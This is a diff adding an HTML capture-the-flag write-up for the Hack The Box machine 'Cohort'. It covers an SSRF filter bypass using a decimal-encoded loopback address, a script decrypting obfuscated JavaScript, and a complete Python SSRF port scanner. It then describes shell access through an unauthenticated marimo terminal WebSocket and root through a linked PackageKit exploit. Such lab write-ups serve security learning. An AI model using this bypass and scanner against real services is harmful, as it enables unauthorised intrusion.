@@ -1,0 +1,283 @@
+<!doctype html>
+<html lang="en">
+<head><base href="../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Cohort - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Cohort, an easy Hack The Box machine: reading a report validator's answers and understanding the flaws in marimo and PackageKit.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="en" data-original-language="en">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Cohort</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2026-09-07">September 7, 2026</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>13 min read</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty easy">Easy</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">SSRF</span>
+                <span class="writeup-tag">Virtual Hosts</span>
+                <span class="writeup-tag">WebSocket</span>
+                <span class="writeup-tag">RCE</span>
+                <span class="writeup-tag">marimo</span>
+                <span class="writeup-tag">PackageKit</span>
+                <span class="writeup-tag">Privilege Escalation</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/cohort/cohort.png" alt="Cohort" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+<h2 id="recon">Reconnaissance</h2>
+<p>Opening the IP redirects us to <code>cohort.htb</code>, and the certificate names the organization <strong>Cohort Analytics</strong>. That is already our first real lead: a domain and a company name to investigate.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/01.png" alt="Initial nmap output with the web services and the Cohort Analytics certificate." width="976" height="627" loading="lazy" decoding="async"></figure>
+<p>The capture shows the whole trip: a <code>301</code> from the IP to the domain, then a <code>200</code> once the homepage loads. Everything from here on targets <code>cohort.htb</code>.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/02.png" alt="Redirect and homepage response from Cohort Analytics." width="1920" height="222" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/03.png" alt="Cohort Analytics homepage and the Client Insights entry point." width="1755" height="951" loading="lazy" decoding="async"></figure>
+<p>On the homepage, <strong>Open Client Insights</strong> opens a form that asks for a <strong>URL</strong> and an expected format instead of a file upload: the server fetches that URL and shows us a preview. A server fetching resources on our behalf is a straight-up <strong>SSRF</strong> candidate.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/04.png" alt="Client Insights form with its validation rules." width="1213" height="597" loading="lazy" decoding="async"></figure>
+
+<h2 id="ssrf">From blocked to the first response</h2>
+<p>First attempt: point it at <code>127.0.0.1</code>. The validator rejects it with <em>Internal or loopback addresses are not permitted</em>, so the filter does catch the address when it is written plainly.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/05.png" alt="The validator rejects the local address." width="558" height="480" loading="lazy" decoding="async"></figure>
+<p><strong>The first bypass:</strong> the same address as a decimal integer, <code>2130706433</code>. The filter is matching text, not the resolved IP, so it does not recognize the number as local - while the request still lands on <code>127.0.0.1</code>. The answer is <code>Reachable. HTTP 200</code> with part of Cohort's HTML.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/06.png" alt="First accepted response: HTTP 200 with Cohort's HTML." width="550" height="610" loading="lazy" decoding="async"></figure>
+<p>The <code>Loading Cohort Analytics</code> line is the important part. It is not just "the target is up": the server actually fetched the content for us and handed it back. That is the <strong>SSRF</strong> doing its thing.</p>
+
+<h2 id="api">A 405 also tells us something</h2>
+<p>The next response looks contradictory: the form marks the target as <em>Reachable</em>, but the message says <em>Method not allowed</em>.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/07.png" alt="Reachable with HTTP 405 and Method not allowed." width="526" height="468" loading="lazy" decoding="async"></figure>
+<p>Both can be true. The service exists and answered - it just does not accept the method we used. Querying it differently returns JSON that identifies it as <code>cohort-insights</code>, so now we have a name for the internal service.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/08.png" alt="HTTP 200 and JSON identifying cohort-insights." width="533" height="481" loading="lazy" decoding="async"></figure>
+
+<h2 id="javascript">How the preview is built</h2>
+<p>Why was the form painting such different results green? The answer was on the client side: the page loads <code>app.js</code>.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/09.png" alt="The app.js reference in the HTML." width="346" height="46" loading="lazy" decoding="async"></figure>
+<p>We pull it down and read it:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/10.png" alt="The obfuscated JavaScript at first glance." width="1908" height="218" loading="lazy" decoding="async"></figure>
+<p>It was obfuscated. Formatting it exposes the function names, but the interesting parts were still encrypted with <strong>AES-GCM</strong> - with the key and IV embedded in the JS itself. This small Python script decrypts it:</p>
+<pre data-language="python"><code>import base64
+from cryptography.hazmat.primitives.ciphers.aead import AESGCM
+
+def decrypt_aes_gcm(key_b64, iv_b64, ciphertext_b64):
+    # Decode from Base64
+    key = base64.b64decode(key_b64)
+    iv = base64.b64decode(iv_b64)
+    ciphertext = base64.b64decode(ciphertext_b64)
+    
+    # Create the AES-GCM instance
+    aesgcm = AESGCM(key)
+    
+    # Decrypt (AES-GCM includes the tag at the end)
+    plaintext = aesgcm.decrypt(iv, ciphertext, None)
+    
+    return plaintext.decode(&#x27;utf-8&#x27;, errors=&#x27;ignore&#x27;)
+
+# Script data
+key_b64 = &quot;NnB02s8+X30K3WtHOjWy4qXJ2F2ihnnSImL6X4GRyZQ=&quot;
+iv_b64 = &quot;fSc+LTJkAMJgRJbQ&quot;
+
+# Put your base64 text here
+ciphertext_b64 = &quot;&quot;&quot;THE base64 content&quot;&quot;&quot;
+
+try:
+    resultado = decrypt_aes_gcm(key_b64, iv_b64, ciphertext_b64)
+    print(&quot;=== CÓDIGO DESCIFRADO ===\n&quot;)
+    print(resultado)
+    
+    # Save to a file
+    with open(&quot;codigo_descifrado.js&quot;, &quot;w&quot;, encoding=&quot;utf-8&quot;) as f:
+        f.write(resultado)
+    print(&quot;\n✅ Saved to &#x27;codigo_descifrado.js&#x27;&quot;)
+    
+except Exception as e:
+    print(f&quot;❌ Error: {e}&quot;)</code></pre>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/11.png" alt="Obfuscated JavaScript next to the recovered functions." width="1220" height="747" loading="lazy" decoding="async"></figure>
+<p>With readable code, the <code>if</code> explains everything: the green message depends on <code>j.ok</code>, which only says whether validation passed. The target's real HTTP status travels separately, in <code>j.fetched_status</code>. That is why a <code>405</code> and a <code>200</code> could both show up green.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/12.png" alt="The form separates the validation result from the target's HTTP status." width="1601" height="970" loading="lazy" decoding="async"></figure>
+<p>The same code also calls an API under <code>/api</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/13.png" alt="API under /api" width="581" height="130" loading="lazy" decoding="async"></figure>
+<p>Hitting its root returns the same <em>Method not allowed</em> as before, which fits the idea that it is the same service listening on port <code>5000</code>. Enumerating endpoints got us nowhere, so we changed tack.</p>
+
+<h2 id="marimo">The analysts' workspace</h2>
+<p>SSRF lets us make requests from the server itself, so we used it to port-scan <code>127.0.0.1</code>: every port becomes a validator request, and the error tells us whether it is open. The scanner:</p>
+<pre data-language="python"><code>import requests
+import json
+from concurrent.futures import ThreadPoolExecutor, as_completed
+import time
+import sys
+
+TARGET = &quot;https://cohort.htb&quot;
+API_ENDPOINT = &quot;/api/validate&quot;
+FORMAT = &quot;json&quot;
+
+INTERNAL_IPS = [&quot;127.0.0.1&quot;]
+PORTS = list(range(1, 65536))
+completed = 0
+total_ports = len(PORTS)
+
+def ip_to_decimal(ip):
+    parts = ip.split(&#x27;.&#x27;)
+    decimal = 0
+    for part in parts:
+        decimal = (decimal &lt;&lt; 8) + int(part)
+    return decimal
+
+def check_port(ip, port):
+    ip_decimal = ip_to_decimal(ip)
+    url = f&quot;http://{ip_decimal}:{port}/&quot;
+    payload = {&quot;url&quot;: url, &quot;format&quot;: FORMAT}
+    
+    try:
+        response = requests.post(f&quot;{TARGET}{API_ENDPOINT}&quot;, json=payload, headers={&quot;Content-Type&quot;: &quot;application/json&quot;}, verify=False, timeout=5)
+        if response.status_code == 200:
+            data = response.json()
+            if data.get(&quot;ok&quot;) == False:
+                error = data.get(&quot;message&quot;, &quot;&quot;)
+                if &quot;Connection refused&quot; in error or &quot;111&quot; in error:
+                    return {&quot;ip&quot;: ip, &quot;port&quot;: port, &quot;open&quot;: False}
+                else:
+                    return {&quot;ip&quot;: ip, &quot;port&quot;: port, &quot;open&quot;: True}
+            else:
+                return {&quot;ip&quot;: ip, &quot;port&quot;: port, &quot;open&quot;: True}
+    except:
+        return {&quot;ip&quot;: ip, &quot;port&quot;: port, &quot;open&quot;: False}
+    return {&quot;ip&quot;: ip, &quot;port&quot;: port, &quot;open&quot;: False}
+
+def scan_ip(ip, ports, max_workers=50):
+    global completed
+    print(f&quot;Scanning {ip} ({ip_to_decimal(ip)})&quot;)
+    open_ports = []
+    chunk_size = 1000
+    chunks = [ports[i:i + chunk_size] for i in range(0, len(ports), chunk_size)]
+    
+    for chunk_idx, chunk in enumerate(chunks):
+        with ThreadPoolExecutor(max_workers=max_workers) as executor:
+            futures = {executor.submit(check_port, ip, port): port for port in chunk}
+            for future in as_completed(futures):
+                try:
+                    result = future.result(timeout=10)
+                    completed += 1
+                    if result[&quot;open&quot;]:
+                        open_ports.append(result)
+                        print(f&quot;Open port: {result[&#x27;port&#x27;]}&quot;)
+                except:
+                    completed += 1
+                
+                progress = (completed / total_ports) * 100
+                bar_length = 40
+                filled_length = int(bar_length * progress // 100)
+                bar = &#x27;#&#x27; * filled_length + &#x27;-&#x27; * (bar_length - filled_length)
+                print(f&quot;\rProgress: |{bar}| {progress:.1f}% - {len(open_ports)} open&quot;, end=&quot;&quot;)
+    
+    print(f&quot;\nDone - Open ports: {len(open_ports)}&quot;)
+    return open_ports
+
+def scan_all_ips(ips, ports, max_workers=50):
+    results = {}
+    for ip in ips:
+        open_ports = scan_ip(ip, ports, max_workers)
+        if open_ports:
+            results[ip] = open_ports
+    return results
+
+if __name__ == &quot;__main__&quot;:
+    print(f&quot;SSRF Scanner - {total_ports} ports&quot;)
+    confirm = input(&quot;Scan all ports? (y/n): &quot;)
+    if confirm.lower() != &#x27;y&#x27;:
+        print(&quot;Cancelled&quot;)
+        sys.exit(0)
+    
+    start_time = time.time()
+    results = scan_all_ips(INTERNAL_IPS, PORTS, max_workers=50)
+    print(f&quot;Time: {time.time() - start_time:.2f}s&quot;)
+    
+    if results:
+        for ip, open_ports in results.items():
+            print(f&quot;{ip} ({ip_to_decimal(ip)}):&quot;)
+            for p in open_ports:
+                print(f&quot;  {p[&#x27;port&#x27;]}&quot;)
+    else:
+        print(&quot;No open ports found&quot;)
+    
+    with open(&quot;resultados.json&quot;, &quot;w&quot;) as f:
+        json.dump(results, f, indent=2)</code></pre>
+<p>A new port shows up: <code>8888</code>.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/14.png" alt="The SSRF scanner progress and response count." width="936" height="230" loading="lazy" decoding="async"></figure>
+<p>Let's point the SSRF at <code>8888</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/15.png" alt="HTML preview of the page behind port 8888." width="458" height="507" loading="lazy" decoding="async"></figure>
+<p>We expected NDJSON, but got an HTML page. Looking into what runs there we find <a href="https://nvd.nist.gov/vuln/detail/CVE-2026-39987">CVE-2026-39987</a>: a pre-auth RCE in <strong>marimo</strong>, a Python notebook environment, through the WebSocket of its terminal (<code>/terminal/ws</code>).</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/16.png" alt="The marimo vulnerability on the NVD." width="856" height="578" loading="lazy" decoding="async"></figure>
+<p>The installed version is <code>0.20.4</code>, which is affected (it was fixed in <code>0.23.0</code>).</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/17.png" alt="Installed marimo version 0.20.4." width="500" height="457" loading="lazy" decoding="async"></figure>
+<p><code>/status</code> on the main vhost ties it together: <code>cohort-edge</code> is nginx in front of several applications - the public site, the API and the analysts' notebooks.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/18.png" alt="Status response from cohort-edge, generated by nginx." width="566" height="602" loading="lazy" decoding="async"></figure>
+<p>And the notebook subdomain resolves straight to <code>127.0.0.1</code>, with no SSRF needed:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/19.png" alt="The marimo notebook vhost responding directly." width="816" height="938" loading="lazy" decoding="async"></figure>
+<p>The page asks for a token, but the terminal's <strong>WebSocket</strong> does not check identity at all. A quick <code>websocat</code> connection gives us a shell as <code>marimo</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/20.png" alt="websocat against /terminal/ws: shell as marimo, uid 1000." width="1091" height="302" loading="lazy" decoding="async"></figure>
+<p>That is <code>uid=1000 (marimo)</code>, not root. One process in the list catches the eye, but it is <strong>Sysmon</strong> - the system monitor - running as root, not our shell:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/21.png" alt="Process list: Sysmon running as root." width="1157" height="53" loading="lazy" decoding="async"></figure>
+
+<h2 id="privesc">From marimo to root</h2>
+<p>Time to escalate. A local CVE check flags several kernel matches, but a version match is only a hint - we still need the real conditions on the box.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/22.png" alt="Kernel version matches in the local report." width="1876" height="236" loading="lazy" decoding="async"></figure>
+<p>PackageKit looks more concrete: <a href="https://ubuntu.com/security/CVE-2026-41651">CVE-2026-41651</a>, known as <em>Pack2TheRoot</em>. We can compare the installed revision with the one Ubuntu patched.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/23.png" alt="Installed package vs Ubuntu's fixed revision." width="1278" height="135" loading="lazy" decoding="async"></figure>
+<p>Both are <code>1.2.8</code>; the Ubuntu suffix is what differs. Cohort's build predates the fix, so it is still vulnerable to Pack2TheRoot, which escalates to root.</p>
+<p>With a PoC from the <a href="https://github.com/shibaaa204/Pack2TheRoot/blob/main/exploit.py">repo</a> we get root, and check the new identity:</p>
+<pre data-language="bash"><code>whoami</code></pre>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/24.png" alt="The terminal returns root as the effective user." width="651" height="352" loading="lazy" decoding="async"></figure>
+<p><code>root</code> effective. Cohort done.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/cohort/25.png" alt="Hack The Box confirming the machine is solved." width="877" height="497" loading="lazy" decoding="async"></figure>
+
+        </div>
+  </article>
+</body>
+</html>
